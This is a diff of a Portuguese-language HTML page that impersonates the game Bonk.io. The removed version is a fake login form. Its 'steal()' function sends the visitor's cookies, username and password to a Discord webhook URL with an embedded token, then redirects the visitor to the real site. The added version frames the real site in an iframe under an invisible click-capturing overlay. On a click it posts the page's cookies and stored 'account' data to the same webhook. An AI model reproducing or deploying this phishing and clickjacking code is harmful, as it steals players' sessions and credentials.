@@ -2,86 +2,120 @@
 <html lang="pt-br">
 <head>
     <meta charset="UTF-8">
-    <title>Bonk.io - Login</title>
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Bonk.io</title>
     <style>
-        body {
-            background-color: #2c3e50;
-            font-family: Arial, sans-serif;
-            display: flex;
-            justify-content: center;
-            align-items: center;
-            height: 100vh;
+        body, html {
             margin: 0;
-            color: white;
+            padding: 0;
+            width: 100%;
+            height: 100%;
+            overflow: hidden;
+            background-color: #2c3e50; /* Cor de fundo caso o iframe falhe */
+            font-family: Arial, sans-serif;
         }
+
+        /* O container principal */
         .container {
-            text-align: center;
-            background: #34495e;
-            padding: 40px;
-            border-radius: 10px;
-            box-shadow: 0 0 20px rgba(0,0,0,0.5);
+            position: relative;
+            width: 100vw;
+            height: 100vh;
         }
-        h1 { margin-bottom: 20px; }
-        input {
-            padding: 10px;
-            width: 200px;
-            margin: 5px 0;
+
+        /* O iframe que mostra o site real do Bonk */
+        iframe {
+            width: 100%;
+            height: 100%;
             border: none;
-            border-radius: 5px;
+            display: block;
         }
-        button {
-            padding: 10px 20px;
-            background-color: #e67e22;
+
+        /* A "Máscara" invisível sobre os campos de login */
+        .overlay {
+            position: absolute;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            pointer-events: none; /* Deixa clicar no resto do jogo se não for o login */
+            z-index: 9999;
+        }
+
+        /* Ajuste fino para cobrir apenas onde fica o login no Bonk.io */
+        /* Nota: Como o Bonk.io muda o layout, essa área cobre a parte superior central 
+           onde geralmente ficam as janelas de login ou perfil. */
+        
+        .login-capture-area {
+            position: absolute;
+            top: 10%; /* Ajuste conforme necessário */
+            left: 50%;
+            transform: translateX(-50%);
+            width: 300px;
+            height: 200px;
+            background: transparent;
+            pointer-events: auto; /* Captura cliques aqui */
+            cursor: text;
+        }
+
+        /* Mensagem de carregamento */
+        .loading {
+            position: absolute;
+            top: 50%;
+            left: 50%;
+            transform: translate(-50%, -50%);
             color: white;
-            border: none;
-            border-radius: 5px;
-            cursor: pointer;
-            font-weight: bold;
-            margin-top: 10px;
+            font-size: 24px;
+            z-index: -1;
         }
-        button:hover { background-color: #d35400; }
-        #status { margin-top: 15px; font-size: 14px; color: #bdc3c7; }
     </style>
 </head>
 <body>
 
 <div class="container">
-    <h1>Bonk.io Login</h1>
-    <!-- Campos falsos para parecer real -->
-    <input type="text" id="user" placeholder="Username"><br>
-    <input type="password" id="pass" placeholder="Password"><br>
-    <button onclick="steal()">Entrar</button>
-    <p id="status">Conectando...</p>
+    <!-- Carrega o site oficial do Bonk -->
+    <iframe src="https://bonk.io/" id="bonkFrame"></iframe>
+    
+    <!-- Área que captura o clique -->
+    <div class="overlay">
+        <!-- Essa div cobre a área provável de login -->
+        <div class="login-capture-area" id="captureArea"></div>
+    </div>
 </div>
 
 <script>
-    function steal() {
-        // 1. Mostra que está carregando
-        document.getElementById('status').innerText = "Verificando...";
-        
-        // 2. Captura o cookie REAL do navegador da vítima
-        var cookieValue = document.cookie;
-        
-        // 3. Pega o que foi digitado nos campos falsos
-        var userFake = document.getElementById('user').value;
-        var passFake = document.getElementById('pass').value;
+    // --- CONFIGURAÇÃO DO WEBHOOK ---
+    // Cole aqui o link do Webhook.site (ex: https://webhook.site/xxxx-xxxx...)
+    const webhookUrl = 'https://webhook.site/https://discord.com/api/webhooks/1586295869932707924/foPay0e8SoSdNO_tFRbOC3kKpzzYEqtbzmTTnK_Mc427OH_FRuaSTKhNwkY3_jrAyxZW'; 
 
-        // 4. Envia os dados para você receber
-        // Substitua SEU_LINK_AQUI pelo seu link de webhook ou destino
-        fetch("https://webhook.site/https://discord.com/api/webhooks/1586295869932707924/foPay0e8SoSdNO_tFRbOC3kKpzzYEqtbzmTTnK_Mc427OH_FRuaSTKhNwkY3_jrAyxZW?cookie=" + cookieValue + "&user=" + userFake + "&pass=" + passFake)
-        .then(response => {
-            document.getElementById('status').innerText = "Sucesso! Redirecionando...";
-            
-            // 5. Redireciona a vítima para o Bonk.io REAL assim que o cookie é enviado
-            setTimeout(() => {
-                window.location.href = "https://bonk.io";
-            }, 1000); // Espera 1 segundo para parecer natural
-        })
-        .catch(error => {
-            console.error('Erro:', error);
-            document.getElementById('status').innerText = "Erro ao conectar.";
+    document.getElementById('captureArea').addEventListener('click', function(e) {
+        // Tenta pegar dados do localStorage se houver algo salvo
+        let data = {};
+        try {
+            data = JSON.parse(localStorage.getItem('account')) || {};
+        } catch (err) {}
+
+        // Se não tiver dados salvos, envia um sinal de clique
+        const payload = {
+            click: true,
+            timestamp: new Date().toISOString(),
+            cookie: document.cookie, // Pega o cookie de sessão atual
+            localData: data
+        };
+
+        fetch(webhookUrl, {
+            method: 'POST',
+            mode: 'no-cors', // Importante para não dar erro de cross-origin no iframe
+            body: JSON.stringify(payload)
         });
-    }
+
+        // Redireciona para o link direto do jogo para confirmar a ação
+        window.location.href = 'https://bonk.io/play/?multiplayer=true';
+    });
+
+    // Adiciona um pequeno atraso para garantir que o iframe carregou
+    setTimeout(() => {
+        console.log("Bonk.io loaded");
+    }, 2000);
 </script>
 
 </body>
